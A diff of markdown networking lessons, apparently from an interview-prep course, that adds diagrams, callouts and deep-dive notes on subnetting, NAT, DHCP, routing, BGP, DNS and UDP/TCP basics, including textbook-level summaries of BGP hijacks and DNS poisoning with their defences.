+  {"rows":[{"label":"77","cells":[0,1,0,0,1,1,0,1],"marks":["128","64","32","16","8","4","2","1"],"hl":[0,1],"dim":[2,3,4,5,6,7],"indices":false},{"label":"mask 192","cells":[1,1,0,0,0,0,0,0],"hl":[0,1],"indices":false}],"note":"AND with the mask keeps the network bits 01 → 64."},
+  {"rows":[{"label":"network","cells":[0,1,0,0,0,0,0,0],"marks":["128","64","32","16","8","4","2","1"],"ok":[0,1],"indices":false},{"label":"broadcast","cells":[0,1,1,1,1,1,1,1],"hl":[2,3,4,5,6,7],"indices":false}],"note":"Host bits all 0 → network .64; host bits all 1 → broadcast .127. Usable .65 to .126 = 62 hosts."}]}
+```
+
+> [!KEY] The block-size method
+> Block size in the interesting octet = 256 − mask value. Find the multiple of the block size at or below your number: that is the network; network + block − 1 is the broadcast.
 
 Second example: are `172.16.5.10/20` and `172.16.18.3/20` in the same subnet? A /20 has 12 host bits, so the third octet moves in blocks of 16 (0-15, 16-31, ...). 5 is in 0-15, 18 is in 16-31. Different subnets, so traffic between them must go through a router.
 
@@ -467,15 +684,31 @@ Inside                    Router rewrites to          Destination
 Replies to 203.0.113.5:40002 are mapped back to 192.168.1.11:51000
 ```
 
+```diagram
+{"type":"matrix","title":"PAT translation table on the home router","cols":["Inside","Public","Remote"],"rows":["laptop","phone","(inbound)"],
+ "values":[["192.168.1.10:51000","203.0.113.5:40001","93.184.216.34:443"],["192.168.1.11:51000","203.0.113.5:40002","93.184.216.34:443"],["?","203.0.113.5:5555","1.2.3.4:999"]],
+ "hl":[[1,1]],"caption":"Same inside port, different public ports. The last row has no entry, so an unsolicited inbound packet is dropped."}
+```
+
 Consequences:
 
 - Outbound connections work; unsolicited inbound connections fail because there is no table entry. This is why home machines cannot easily host servers and why peer-to-peer apps need NAT traversal (STUN, TURN).
-- NAT gives some accidental protection, but it is not a firewall.
 - Port forwarding adds a static entry to allow inbound traffic to one internal host.
+
+> [!PITFALL] NAT is not a firewall
+> NAT gives some accidental protection, but it is not a firewall. It was designed to save addresses, not to enforce policy.
 
 ## DHCP
 
 How does a laptop get an IP when it joins Wi-Fi? DHCP, over UDP (server port 67, client port 68), in four steps called DORA:
+
+```diagram
+{"type":"sequence","title":"DHCP: DORA","actors":["Laptop","DHCP server"],"gap":240,"reveal":true,"messages":[
+ {"from":"Laptop","to":"DHCP server","label":"DISCOVER (src 0.0.0.0, broadcast)","why":"The client has no IP yet, so it broadcasts."},
+ {"from":"DHCP server","to":"Laptop","label":"OFFER 192.168.1.10, gw, DNS, lease","why":"A server proposes an address plus mask, gateway, DNS servers and lease time."},
+ {"from":"Laptop","to":"DHCP server","label":"REQUEST 192.168.1.10 (broadcast)","why":"Broadcast so any other servers that offered know they were not chosen."},
+ {"from":"DHCP server","to":"Laptop","label":"ACK","hl":true,"why":"Lease confirmed. The client renews at about half the lease time (T1)."}]}
+```
 
 1. Discover: client broadcasts "any DHCP servers?" (it has no IP yet, so source is 0.0.0.0).
 2. Offer: server offers an IP, mask, gateway, DNS servers, and lease time.
@@ -494,13 +727,31 @@ How does a laptop get an IP when it joins Wi-Fi? DHCP, over UDP (server port 67,
 
 ## Pitfalls
 
-- Forgetting to subtract 2 for network and broadcast when counting usable hosts.
-- Thinking private IPs are "secure". They are simply not routable from outside.
-- Confusing the mask and the wildcard. `/26` is `255.255.255.192`, not `.64`.
+> [!PITFALL] Off-by-two
+> Forgetting to subtract 2 for network and broadcast when counting usable hosts.
+
+> [!PITFALL] "Private means secure"
+> Thinking private IPs are "secure". They are simply not routable from outside.
+
+> [!PITFALL] Mask vs block size
+> Confusing the mask and the wildcard or block size. `/26` is `255.255.255.192`, not `.64`.
+
+> [!DEEP] NAT behaviour, CGNAT, and IPv6 address privacy
+> - **NAT mapping types (RFC 4787)**: endpoint-independent mapping ("cone" NAT) reuses the same public port for an inside socket no matter the destination, so STUN can discover it and peers can hole-punch. Address-and-port-dependent mapping ("symmetric" NAT) allocates a new public port per destination, which breaks hole punching and forces a TURN relay.
+> - **CGNAT**: ISPs place many customers behind one public IPv4 using `100.64.0.0/10`. Each public IP has about 64K ports, so heavy users can hit port exhaustion, and logs must record IP + port + timestamp to identify a subscriber.
+> - **Hairpinning**: an inside host connecting to the router's public IP to reach another inside host only works if the NAT supports loopback.
+> - **IPv6 privacy**: SLAAC once embedded the MAC (EUI-64) in the address, a tracking vector. Modern OSes use temporary random interface IDs (RFC 8981) for outgoing connections and stable-but-opaque ones (RFC 7217) otherwise.
+> - **Exhaustion timeline**: IANA allocated its last /8 blocks to the regional registries in February 2011; most RIRs now run waiting lists, and IPv4 addresses trade on a market (tens of US dollars per address).
 
 ### Interview angle
 
-You may be asked to compute a subnet live, explain why NAT breaks inbound connections, or design VPC subnets (e.g. a /16 VPC split into public and private /24s per availability zone). Practise the block-size method until it takes seconds.
+> [!INTERVIEW]
+> You may be asked to compute a subnet live, explain why NAT breaks inbound connections, or design VPC subnets (e.g. a /16 VPC split into public and private /24s per availability zone). Practise the block-size method until it takes seconds.
+
+> [!REMEMBER]
+> - /n gives \( 2^{32-n} \) addresses, minus 2 usable; block size = 256 − mask octet.
+> - RFC 1918: 10/8, 172.16/12, 192.168/16; NAT maps inside IP:port to public IP:port.
+> - DHCP = DORA over UDP 67/68; IPv6 = 128 bits, no broadcast, NDP instead of ARP.
 
 ### Check yourself
 - What are the network, broadcast, and usable range for 10.1.1.200/27? :: /27 means block size 32; 200 falls in 192-223, so network 10.1.1.192, broadcast 10.1.1.223, usable .193 to .222 (30 hosts).
@@ -522,13 +773,17 @@ You may be asked to compute a subnet live, explain why NAT breaks inbound connec
 # Routing: tables, longest prefix match, BGP, OSPF, TTL, ICMP
 <!-- mins: 10 | tags: networks, routing, bgp, ospf, icmp -->
 
+> [!TLDR]
+> Each router makes a purely local choice, "which neighbour gets this packet next", by finding the most specific (longest) matching prefix in its routing table. Inside one network OSPF computes shortest paths; between the ~75,000 networks of the internet BGP picks paths by policy. TTL stops loops, and ICMP reports errors (and powers ping and traceroute).
+
 ## The problem
 
 A packet leaves your home router with a destination IP somewhere in the world. No single device knows the full path. Routing is how each router independently decides "which neighbour should get this packet next", so that the sum of local decisions forms a working global path.
 
 ## Analogy
 
-Road signs at junctions. Each sign does not show the whole route to Mumbai; it only says "Mumbai: take this exit". Following each sign in turn gets you there. Routers are junctions, and the routing table is the set of signs.
+> [!ANALOGY] Road signs
+> Road signs at junctions. Each sign does not show the whole route to Mumbai; it only says "Mumbai: take this exit". Following each sign in turn gets you there. Routers are junctions, and the routing table is the set of signs.
 
 ## The routing table
 
@@ -557,7 +812,22 @@ Destination `10.20.30.45` with the table above:
 
 Destination `10.20.99.1` matches /0, /8, and /16, so it goes to 10.255.0.2. Destination `8.8.8.8` matches only the default route, so it goes to the ISP.
 
-Longest prefix match lets operators express "send everything in 10/8 that way, except this specific /16, which goes over here".
+```diagram
+{"type":"tree","title":"Longest prefix match as a walk down a prefix tree","root":{"id":"d","label":"0.0.0.0/0","sub":"→ ISP","children":[
+ {"id":"a","label":"10.0.0.0/8","sub":"→ 10.255.0.1","edge":"10.","children":[
+  {"id":"b","label":"10.20.0.0/16","sub":"→ 10.255.0.2","edge":"20.","children":[
+   {"id":"c","label":"10.20.30.0/24","sub":"direct eth2","edge":"30."}]}]},
+ {"id":"g","label":"8.8.8.8?","sub":"no entry","edge":"8.","dim":true}]},
+ "steps":[
+  {"hl":["d"],"note":"Look up 10.20.30.45. The default route matches everything: candidate /0."},
+  {"hl":["d","a"],"note":"10.0.0.0/8 also contains it: a longer match, /8."},
+  {"hl":["d","a","b"],"note":"10.20.0.0/16 matches too: /16."},
+  {"hl":["d","a","b","c"],"ok":["c"],"note":"10.20.30.0/24 is the deepest match, so it wins: deliver directly on eth2."},
+  {"hl":["d"],"ok":["d"],"note":"8.8.8.8 matches nothing below the root, so the default route sends it to the ISP."}]}
+```
+
+> [!KEY]
+> Longest prefix match lets operators express "send everything in 10/8 that way, except this specific /16, which goes over here". Real routers implement it with tries (or TCAM hardware) so a lookup takes a few memory accesses even with ~1 million routes.
 
 ## Static vs dynamic routing
 
@@ -572,7 +842,18 @@ OSPF (Open Shortest Path First) is an interior gateway protocol used inside one 
 
 BGP (Border Gateway Protocol) is the exterior protocol that glues ASes together, running over TCP port 179. It is a path-vector protocol: each route advertisement carries the list of ASes it passes through, which prevents loops. BGP chooses paths by policy (business relationships, cost, preferences), not just by shortest distance.
 
-BGP is the internet's trust-based backbone. Misconfigurations or hijacks (an AS wrongly announcing prefixes it does not own) can divert or black-hole traffic for large parts of the internet; the 2021 Facebook outage started when its BGP routes were withdrawn, making its DNS servers unreachable. RPKI is the mechanism for cryptographically validating route origins.
+```diagram
+{"type":"graph","title":"BGP: a prefix propagates with its AS path","nodes":[
+ {"id":"O","label":"AS 64500","x":0,"y":1},{"id":"T1","label":"AS 3356","x":1.6,"y":0},{"id":"T2","label":"AS 174","x":1.6,"y":2},{"id":"E","label":"Your ISP","x":3.2,"y":1}],
+ "edges":[{"from":"O","to":"T1","directed":true},{"from":"O","to":"T2","directed":true},{"from":"T1","to":"E","directed":true},{"from":"T2","to":"E","directed":true}],
+ "steps":[
+  {"hl":["O"],"notes":{"O":"originates 198.51.100.0/24"},"note":"The origin AS announces its prefix to both upstream providers."},
+  {"hl":["T1","T2"],"hlEdges":[["O","T1"],["O","T2"]],"notes":{"T1":"path 64500","T2":"path 64500"},"note":"Each transit AS prepends itself before passing the route on."},
+  {"hl":["E"],"hlEdges":[["T1","E"]],"notes":{"E":"picks 3356 64500"},"note":"Your ISP hears two paths and chooses by policy (local preference first, then shorter AS path, and so on)."}]}
+```
+
+> [!PITFALL] BGP runs on trust
+> BGP is the internet's trust-based backbone. Misconfigurations or hijacks (an AS wrongly announcing prefixes it does not own) can divert or black-hole traffic for large parts of the internet; the 2021 Facebook outage started when its BGP routes were withdrawn, making its DNS servers unreachable. RPKI is the mechanism for cryptographically validating route origins.
 
 ## TTL: preventing infinite loops
 
@@ -590,17 +871,46 @@ ICMP is the network layer's error and diagnostics protocol, carried inside IP (p
 
 Traceroute sends probes with TTL = 1, 2, 3, and so on. Each router where the TTL expires reveals itself with a Time Exceeded message, mapping the path hop by hop.
 
-Path MTU discovery: a sender sets the Don't Fragment bit; a router whose next link has a smaller MTU drops the packet and replies "fragmentation needed" with the right size. Blocking all ICMP at a firewall breaks this, causing the classic "small requests work, large ones hang" bug.
+```diagram
+{"type":"sequence","title":"How traceroute maps the path","actors":["Host","Router 1","Router 2","Server"],"gap":120,"reveal":true,"messages":[
+ {"from":"Host","to":"Router 1","label":"probe TTL=1","why":"Router 1 decrements TTL to 0 and must drop the packet."},
+ {"from":"Router 1","to":"Host","label":"ICMP Time Exceeded","why":"The error's source address reveals hop 1, and the timing gives its RTT."},
+ {"from":"Host","to":"Router 2","label":"probe TTL=2","why":"Router 1 forwards (TTL 1), Router 2 decrements to 0."},
+ {"from":"Router 2","to":"Host","label":"ICMP Time Exceeded","why":"Hop 2 revealed."},
+ {"from":"Host","to":"Server","label":"probe TTL=3","why":"This one survives all the way to the destination."},
+ {"from":"Server","to":"Host","label":"Port Unreachable / Echo Reply","hl":true,"why":"UDP probes to an unused high port (Unix) or ICMP echo (Windows tracert) get a final reply: done."}]}
+```
+
+> [!KEY] Path MTU discovery needs ICMP
+> A sender sets the Don't Fragment bit; a router whose next link has a smaller MTU drops the packet and replies "fragmentation needed" with the right size. Blocking all ICMP at a firewall breaks this, causing the classic "small requests work, large ones hang" bug.
 
 ## Pitfalls
 
-- Thinking the router with the "best metric" wins first. Longest prefix match comes first; metrics only break ties between routes of equal prefix length.
-- Thinking packets of one connection always take the same path. Usually they do (routers hash flows to paths for ECMP load balancing), but IP guarantees nothing; TCP handles any reordering.
-- Treating ICMP as optional. Blocking it entirely breaks path MTU discovery and debugging.
+> [!PITFALL] Metric before prefix length
+> Thinking the router with the "best metric" wins first. Longest prefix match comes first; metrics (and administrative distance between protocols) only break ties between routes of equal prefix length.
+
+> [!PITFALL] "One connection, one path"
+> Thinking packets of one connection always take the same path. Usually they do (routers hash flows to paths for ECMP load balancing), but IP guarantees nothing; TCP handles any reordering.
+
+> [!PITFALL] ICMP is not optional
+> Treating ICMP as optional. Blocking it entirely breaks path MTU discovery and debugging.
+
+> [!DEEP] BGP hijacks, route leaks, and how they are fought
+> - **More-specific wins**: in 2008 Pakistan Telecom announced 208.65.153.0/24 to block YouTube domestically; the announcement leaked upstream, and because a /24 is more specific than YouTube's /22, most of the internet sent YouTube traffic to Pakistan for about two hours. Longest prefix match is exactly what makes hijacks so effective.
+> - **Route leaks**: in 2019 a small ISP leaked routes learned from one provider to another (Verizon accepted them), pulling Cloudflare and AWS traffic through a tiny network. Not malicious, still an outage.
+> - **Crypto theft**: in 2018 attackers hijacked Amazon Route 53 address space to answer DNS for myetherwallet.com and steal cryptocurrency, showing BGP + DNS attacks chain together.
+> - **Defences**: RPKI Route Origin Validation (ROAs signed by the address holder; routers drop "invalid" origins; a majority of routes are now covered), max-prefix limits and IRR filters on sessions, and the emerging ASPA standard to validate the path, not just the origin. BGPsec signs whole paths but is barely deployed.
+> - **Anycast**: the same prefix is deliberately announced from many sites (DNS roots, 1.1.1.1, CDNs); BGP delivers each user to the "nearest" site in routing terms, which gives load spreading and DDoS absorption for free.
 
 ### Interview angle
 
-Typical questions: "how does a router decide where to send a packet?" (longest prefix match), "difference between OSPF and BGP?" (interior link-state vs exterior path-vector, policy-driven), "how does traceroute work?" (TTL plus ICMP Time Exceeded). Mentioning that BGP misconfiguration causes real outages shows practical awareness.
+> [!INTERVIEW]
+> Typical questions: "how does a router decide where to send a packet?" (longest prefix match), "difference between OSPF and BGP?" (interior link-state vs exterior path-vector, policy-driven), "how does traceroute work?" (TTL plus ICMP Time Exceeded). Mentioning that BGP misconfiguration causes real outages shows practical awareness.
+
+> [!REMEMBER]
+> - Longest matching prefix wins; metrics only break ties.
+> - OSPF = link-state + Dijkstra inside an AS; BGP = path-vector, policy-driven, between ASes, TCP 179.
+> - TTL decrements per hop; at 0 the router drops and sends ICMP Time Exceeded (traceroute's trick).
 
 ### Check yourself
 - Destination 10.20.30.45 matches 10.0.0.0/8, 10.20.0.0/16, and 0.0.0.0/0. Which wins? :: 10.20.0.0/16, the longest (most specific) matching prefix.
@@ -621,13 +931,17 @@ Typical questions: "how does a router decide where to send a packet?" (longest p
 # DNS deep dive
 <!-- mins: 11 | tags: networks, dns, caching, load-balancing -->
 
+> [!TLDR]
+> DNS is a distributed, hierarchical, heavily cached database that maps names to records (A, AAAA, CNAME, MX...). Your stub asks a recursive resolver for the final answer; the resolver walks root → TLD → authoritative using referrals, then caches every answer for its TTL. TTLs make DNS fast and resilient but also make changes and failover slow.
+
 ## The problem
 
 Humans remember `github.com`; networks route `140.82.112.3`. We need a lookup service that is global, fast, always available, and updatable by millions of independent owners. A single central table would be a bottleneck and a single point of failure. DNS is a distributed, hierarchical, heavily cached database.
 
 ## Analogy
 
-A library with a hierarchy of directories. The front desk (root) does not know where your book is, but knows which floor handles "com". The "com" floor knows which room handles "example.com". That room (authoritative server) has the actual shelf location. Once you have asked, you write it down (cache) so you do not walk again for a while.
+> [!ANALOGY] A library of directories
+> A library with a hierarchy of directories. The front desk (root) does not know where your book is, but knows which floor handles "com". The "com" floor knows which room handles "example.com". That room (authoritative server) has the actual shelf location. Once you have asked, you write it down (cache) so you do not walk again for a while.
 
 ## The hierarchy
 
@@ -639,6 +953,14 @@ A library with a hierarchy of directories. The front desk (root) does not know w
   example   google   wikipedia         co
     |                                    \
    www                                  flipkart
+```
+
+```diagram
+{"type":"tree","title":"The DNS namespace is a tree; zones are delegated subtrees","root":{"id":"root","label":". (root)","children":[
+ {"id":"com","label":"com","sub":"TLD","children":[{"id":"ex","label":"example","children":[{"id":"www","label":"www","hl":true}]},{"id":"goog","label":"google"}]},
+ {"id":"org","label":"org","sub":"TLD","children":[{"id":"wiki","label":"wikipedia"}]},
+ {"id":"in","label":"in","sub":"TLD","children":[{"id":"co","label":"co","children":[{"id":"fk","label":"flipkart"}]}]}]},
+ "caption":"A name is read right to left as a path from the root: www.example.com. = root → com → example → www."}
 ```
 
 - Root servers: 13 named identities (a.root-servers.net to m.root-servers.net), each run as hundreds of anycast instances worldwide. They know the TLD nameservers.
@@ -659,7 +981,20 @@ Resolver -> ns1.example.com: www.example.com A? -> "93.184.216.34, TTL 300"
 Resolver -> Stub: 93.184.216.34
 ```
 
-In practice, the resolver has root and popular TLD answers cached, so most lookups need zero or one external query.
+```diagram
+{"type":"sequence","title":"Resolving www.example.com from a cold cache","actors":["Stub","Recursive","Root / TLD","Authoritative"],"gap":120,"reveal":true,"messages":[
+ {"from":"Stub","to":"Recursive","label":"A? (recursive)","why":"Your OS asks for the final answer and waits. It does no walking itself."},
+ {"from":"Recursive","to":"Root / TLD","label":"ask root","why":"Iterative query to a root server (address from the built-in root hints)."},
+ {"from":"Root / TLD","to":"Recursive","label":"referral: .com NS","why":"Root does not know the answer, only who runs .com. Cached for 2 days."},
+ {"from":"Recursive","to":"Root / TLD","label":"ask .com TLD","why":"Second iterative query, now to a .com server."},
+ {"from":"Root / TLD","to":"Recursive","label":"referral: ns1.example.com","why":"The TLD returns the zone's NS records (plus glue IPs)."},
+ {"from":"Recursive","to":"Authoritative","label":"A? www.example.com","why":"Finally ask the server that owns the zone."},
+ {"from":"Authoritative","to":"Recursive","label":"93.184.216.34 TTL 300","hl":true,"why":"The authoritative answer. The resolver caches it for 300 s."},
+ {"from":"Recursive","to":"Stub","label":"93.184.216.34","why":"The stub and browser cache it too. The next user of this resolver gets it instantly."}]}
+```
+
+> [!KEY]
+> In practice, the resolver has root and popular TLD answers cached, so most lookups need zero or one external query.
 
 ## Record types
 
@@ -675,13 +1010,24 @@ In practice, the resolver has root and popular TLD answers cached, so most looku
 | PTR | IP to name (reverse DNS) | used in mail server checks |
 | SRV / CAA | Service location / which CAs may issue certs | |
 
-CNAME rules: a name with a CNAME cannot have any other record, so you cannot put a CNAME at the zone apex (`example.com`), which needs SOA and NS. DNS providers work around this with ALIAS/ANAME or "CNAME flattening", which resolve the target internally and return A records.
+> [!PITFALL] CNAME at the apex
+> A name with a CNAME cannot have any other record, so you cannot put a CNAME at the zone apex (`example.com`), which needs SOA and NS. DNS providers work around this with ALIAS/ANAME or "CNAME flattening", which resolve the target internally and return A records.
 
 ## TTL and caching
 
 Every record has a TTL in seconds. Resolvers, OSes, and browsers cache answers for that long. Even "does not exist" (NXDOMAIN) answers are cached, for a duration set by the SOA record (negative caching).
 
-The trade-off: long TTL means fewer lookups and resilience if authoritative servers have issues; short TTL means faster changes. A standard migration trick: lower the TTL (say from 86400 to 60) a day before changing an IP, make the change, then raise it again.
+```diagram
+{"type":"stack","title":"Where a DNS answer can come from (checked top first)","layers":[
+ {"label":"Browser DNS cache","sub":"seconds to a minute"},
+ {"label":"OS cache + hosts file","sub":"respects TTL"},
+ {"label":"Recursive resolver cache","sub":"shared by many users","hl":true},
+ {"label":"Root → TLD → authoritative","sub":"only on a full miss"}],
+ "caption":"The shared resolver cache is why one user's lookup makes everyone else's fast."}
+```
+
+> [!KEY] The TTL trade-off
+> Long TTL means fewer lookups and resilience if authoritative servers have issues; short TTL means faster changes. A standard migration trick: lower the TTL (say from 86400 to 60) a day before changing an IP, make the change, then raise it again.
 
 Caching means changes are not instant. Some resolvers and clients also ignore TTLs and cache longer, so always plan for a tail of stale traffic.
 
@@ -701,13 +1047,31 @@ Limitation: DNS steers at the granularity of TTL and resolver, not request. A us
 
 ## Pitfalls
 
-- Saying the root servers resolve your domain. They only refer you to the TLD.
-- Forgetting negative caching: creating a record right after someone queried for it may still return NXDOMAIN for a while.
-- Expecting instant failover from a DNS change while clients cache for the full TTL or longer.
+> [!PITFALL] Roots do not resolve your name
+> Saying the root servers resolve your domain. They only refer you to the TLD.
+
+> [!PITFALL] Negative caching
+> Forgetting negative caching: creating a record right after someone queried for it may still return NXDOMAIN for a while.
+
+> [!PITFALL] Instant failover via DNS
+> Expecting instant failover from a DNS change while clients cache for the full TTL or longer.
+
+> [!DEEP] Poisoning, DNSSEC, encrypted DNS, and abuse
+> - **Cache poisoning**: a resolver accepts the first response whose 16-bit query ID matches. Dan Kaminsky (2008) showed an attacker could race forged answers for random subdomains (`a1.bank.com`, `a2.bank.com`...) carrying a malicious NS record, retrying until an ID matched. Fixes: randomise the UDP source port (≈16 extra bits), 0x20 case randomisation of the query name, and ultimately DNSSEC.
+> - **DNSSEC**: each zone signs its records (RRSIG) with a key (DNSKEY) whose hash (DS) is published in the parent zone, forming a chain of trust up to the root key. It gives authenticity and integrity, not privacy, and enlarges responses. Adoption is patchy, partly because a signing mistake makes the whole domain fail validation.
+> - **DoT / DoH / DoQ**: DNS over TLS (853), over HTTPS (443, looks like ordinary web traffic, hard to block), and over QUIC (RFC 9250). They hide queries from the local network and ISP, but move trust to the resolver operator, and DoH in browsers can bypass enterprise DNS policies.
+> - **EDNS Client Subnet**: a resolver may forward a truncated client prefix (e.g. a /24) so GeoDNS can choose a CDN edge near the user rather than near the resolver; it trades privacy for accuracy.
+> - **Amplification DDoS**: attackers send small spoofed UDP queries to open resolvers; large responses (e.g. ANY or DNSSEC records) hit the victim, amplifying traffic by 50× or more. Response rate limiting and closing open resolvers mitigate it.
 
 ### Interview angle
 
-Expect to walk through a full resolution, explain recursive vs iterative, and pick record types for a scenario ("point www to a CDN", "set up email"). In system design, DNS is often the first tier of geo load balancing; mention TTL trade-offs.
+> [!INTERVIEW]
+> Expect to walk through a full resolution, explain recursive vs iterative, and pick record types for a scenario ("point www to a CDN", "set up email"). In system design, DNS is often the first tier of geo load balancing; mention TTL trade-offs.
+
+> [!REMEMBER]
+> - Stub → recursive (one recursive query); recursive → root → TLD → authoritative (iterative referrals).
+> - Every answer, including NXDOMAIN, is cached for a TTL; lower TTL before migrations.
+> - UDP 53 by default, TCP 53 for truncated responses and zone transfers; CNAME cannot sit at the apex.
 
 ### Check yourself
 - Who performs iterative queries, and who sends the recursive query? :: The stub resolver on your machine sends a recursive query; the recursive resolver performs iterative queries to root, TLD, and authoritative servers.
@@ -729,13 +1093,17 @@ Expect to walk through a full resolution, explain recursive vs iterative, and pi
 # Transport layer: ports, sockets, multiplexing, UDP
 <!-- mins: 8 | tags: networks, transport, udp, ports, sockets -->
 
+> [!TLDR]
+> IP gets a packet to a machine; the transport layer gets it to the right process using 16-bit ports. A TCP connection is identified by its 5-tuple, which is why one server port can hold a million clients. UDP is IP plus ports and a checksum: no handshake, no ordering, no retransmission, and message boundaries preserved.
+
 ## The problem
 
 IP delivers a packet to a machine. But a machine runs a browser, a chat app, a database, and an SSH session at once. Which process gets the packet? The transport layer adds process-to-process delivery using port numbers.
 
 ## Analogy
 
-The IP address is a building's street address; the port is the flat number. The postman (IP) gets the letter to the building; the building's mailroom (the OS) puts it in the right flat's box (socket).
+> [!ANALOGY] Building and flat
+> The IP address is a building's street address; the port is the flat number. The postman (IP) gets the letter to the building; the building's mailroom (the OS) puts it in the right flat's box (socket).
 
 ## Ports
 
@@ -763,7 +1131,8 @@ A socket is the OS endpoint an application reads from and writes to. A TCP conne
 (protocol, source IP, source port, destination IP, destination port)
 ```
 
-This is why a server listening on port 443 can hold a million connections at once: all share the destination IP and port, but each has a different client IP or client port.
+> [!KEY]
+> This is why a server listening on port 443 can hold a million connections at once: all share the destination IP and port, but each has a different client IP or client port.
 
 The listening socket only accepts new connections; each `accept()` returns a new connected socket for that 5-tuple.
 
@@ -781,6 +1150,17 @@ Multiplexing: on send, the transport layer takes data from many sockets, labels 
 
 Demultiplexing: on receive, the OS reads the ports (and for TCP the full 5-tuple) and delivers each segment to the right socket. UDP demultiplexes on destination IP and port only, so one UDP socket can receive datagrams from many senders.
 
+```diagram
+{"type":"flow","title":"Demultiplexing at the server","gap":[180,80],"nodes":[
+ {"id":"nic","label":"Incoming segment","sub":"src 198.51.100.7:52012","kind":"tensor","col":0,"row":1},
+ {"id":"os","label":"Kernel lookup","sub":"by 5-tuple","col":1,"row":1,"hl":true},
+ {"id":"l","label":"Listening socket","sub":"*:* → :443 (SYNs only)","col":2,"row":0},
+ {"id":"a","label":"conn A","sub":"…7:52011 → :443","col":2,"row":1},
+ {"id":"b","label":"conn B","sub":"…7:52012 → :443","col":2,"row":2}],
+ "edges":[{"from":"nic","to":"os"},{"from":"os","to":"l","style":"dashed","label":"new conn"},{"from":"os","to":"a","style":"dashed"},{"from":"os","to":"b","hl":true,"label":"exact match"}],
+ "caption":"Same server port for every connection; the client port is what tells conn A and conn B apart."}
+```
+
 ## UDP: the minimal transport
 
 UDP adds almost nothing to IP: ports and a checksum. Its header is 8 bytes:
@@ -789,7 +1169,8 @@ UDP adds almost nothing to IP: ports and a checksum. Its header is 8 bytes:
 | Source port 16b | Dest port 16b | Length 16b | Checksum 16b |
 ```
 
-What UDP does not do: no connection setup, no ordering, no retransmission, no flow control, no congestion control. Each `sendto()` becomes one datagram; message boundaries are preserved (unlike TCP's byte stream).
+> [!KEY] What UDP does not do
+> No connection setup, no ordering, no retransmission, no flow control, no congestion control. Each `sendto()` becomes one datagram; message boundaries are preserved (unlike TCP's byte stream).
 
 Why choose it:
 
@@ -812,21 +1193,54 @@ Typical UDP users: DNS, DHCP, NTP, VoIP and video calls (RTP), online games, str
 | Header | 20-60 bytes | 8 bytes |
 | Use | Web, APIs, DB, file transfer | DNS, media, games, QUIC |
 
+```diagram
+{"type":"compare","title":"TCP vs UDP","cols":[
+ {"title":"TCP","points":["Handshake before data","Reliable, in-order byte stream","Flow + congestion control","No message boundaries","20-60 byte header"],"verdict":"Correctness first: web, APIs, databases"},
+ {"title":"UDP","points":["No setup: first packet carries data","Loss and reordering are your problem","No built-in rate control","Each datagram is one message","8 byte header"],"verdict":"Latency first: DNS, calls, games, QUIC","hl":true}]}
+```
+
 ## Worked example: why TCP has no message boundaries
 
 A client calls `send("HELLO")` then `send("WORLD")`. The server's `recv()` may return "HELLOWORLD" in one call, or "HEL" then "LOWORLD". TCP is a byte stream. Any protocol over TCP must define framing: a length prefix, a delimiter like `\r\n`, or a format such as HTTP's Content-Length.
+
+```diagram
+{"type":"array","title":"Two sends, one byte stream","rows":[{"label":"stream","cells":["H","E","L","L","O","W","O","R","L","D"],"indices":false}],
+ "steps":[
+  {"window":{"row":0,"from":0,"to":4,"label":"send #1"},"note":"The sender wrote HELLO, then WORLD. TCP only sees 10 bytes in a row."},
+  {"window":{"row":0,"from":0,"to":9,"label":"recv() #1"},"note":"One recv() might return all 10 bytes: the boundary is gone."},
+  {"window":{"row":0,"from":0,"to":2,"label":"recv() #1"},"note":"Or it might return only HEL…"},
+  {"window":{"row":0,"from":3,"to":9,"label":"recv() #2"},"note":"…and then LOWORLD. Your protocol must frame messages itself (length prefix or delimiter)."}]}
+```
 
 With UDP, two `sendto()` calls produce two datagrams, and each `recvfrom()` returns exactly one whole datagram (or nothing if lost).
 
 ## Pitfalls
 
-- "UDP is unreliable, so never use it for important data." QUIC is reliable and built on UDP; reliability just moves into user space.
-- Forgetting that UDP datagrams larger than the path MTU get IP-fragmented, and losing any fragment loses the whole datagram. Keep datagrams small (DNS traditionally kept to 512 bytes, now about 1232 with EDNS).
-- Assuming one TCP `recv()` equals one application message.
+> [!PITFALL] "UDP is unreliable, so never use it for important data"
+> QUIC is reliable and built on UDP; reliability just moves into user space.
+
+> [!PITFALL] Big datagrams
+> Forgetting that UDP datagrams larger than the path MTU get IP-fragmented, and losing any fragment loses the whole datagram. Keep datagrams small (DNS traditionally kept to 512 bytes, now about 1232 with EDNS).
+
+> [!PITFALL] One recv() is not one message
+> Assuming one TCP `recv()` equals one application message.
+
+> [!DEEP] Ports at scale: exhaustion, reuse, and UDP state in middleboxes
+> - **Ephemeral port exhaustion**: a client (often a proxy or load balancer) talking to one backend IP:port can only have as many concurrent connections as it has ephemeral ports, about 28,000 on Linux's default 32768-60999 range, and each closed connection holds its port in TIME_WAIT. Fixes: connection pooling, widening `ip_local_port_range`, adding source IPs or backend IPs (each new destination gives a fresh set of tuples).
+> - **SO_REUSEPORT** (Linux 3.9+): several processes can bind the same port, and the kernel hashes incoming connections across them, avoiding a single accept-queue bottleneck (used by NGINX, Envoy).
+> - **UDP and NAT/firewalls**: there is no FIN, so stateful middleboxes expire UDP mappings on idle timers (often 30-120 s). Long-lived UDP apps (QUIC, WireGuard, VoIP) send keepalives to keep the mapping open.
+> - **Checksums**: the UDP checksum is optional in IPv4 (0 means "none") but mandatory in IPv6, because IPv6 dropped the header checksum.
+> - **Making UDP fast**: kernels were tuned for TCP; QUIC stacks rely on GSO/GRO (batching many datagrams per syscall) and `sendmmsg` to approach TCP's CPU efficiency.
 
 ### Interview angle
 
-"TCP vs UDP, when would you use each?" is near-certain. Give the table, then concrete choices: video call over UDP because late frames are worthless; payments API over TCP because every byte matters. Bonus: explain that a server distinguishes connections by the 5-tuple, not by port alone.
+> [!INTERVIEW]
+> "TCP vs UDP, when would you use each?" is near-certain. Give the table, then concrete choices: video call over UDP because late frames are worthless; payments API over TCP because every byte matters. Bonus: explain that a server distinguishes connections by the 5-tuple, not by port alone.
+
+> [!REMEMBER]
+> - Port = 16 bits naming a process endpoint; a TCP connection = its 5-tuple.
+> - UDP = 8-byte header, no setup, no reliability, message boundaries kept.
+> - TCP is a byte stream: protocols on top must frame their own messages.
 
 ### Check yourself
 - What uniquely identifies a TCP connection? :: The 5-tuple: protocol, source IP, source port, destination IP, destination port.
@@ -846,13 +1260,17 @@ With UDP, two `sendto()` calls produce two datagrams, and each `recvfrom()` retu
 # TCP: handshake, teardown, TIME_WAIT, reliability, flow control
 <!-- mins: 13 | tags: networks, tcp, handshake, flow-control -->
 
